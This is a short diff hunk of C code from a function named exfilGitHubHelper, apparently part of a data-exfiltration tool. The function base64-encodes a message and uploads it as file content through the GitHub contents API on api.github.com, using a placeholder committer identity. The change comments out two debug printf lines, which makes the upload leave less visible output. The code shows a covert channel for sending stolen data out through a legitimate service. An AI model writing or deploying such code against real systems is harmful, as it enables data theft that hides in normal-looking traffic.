@@ -48,14 +48,14 @@ void exfilGitHubHelper(char* github_username, char* github_repo, char* message, 
     time(&raw_time);
     char path[strlen(github_username)+strlen(github_repo)+48];
     snprintf(path, sizeof(path), "repos/%s/%s/contents/%ld", github_username, github_repo, (long)raw_time);
-    printf("%s\n", path);
+    // printf("%s\n", path);
 
     // Create parameter of POST request
     char* encoded_text = base64encode(message);
     char* parameter_template = "{\"message\":\"my commit message\",\"committer\":{\"name\":\"Monalisa Octocat\",\"email\":\"octocat@github.com\"},\"content\":\"%s\"}";
     char parameter[strlen(parameter_template)+strlen(encoded_text)];
     snprintf(parameter, sizeof(parameter), parameter_template, encoded_text);
-    printf("%s\n", parameter);
+    // printf("%s\n", parameter);
 
     char* hostname = "api.github.com";
     char* portNumber = "443";
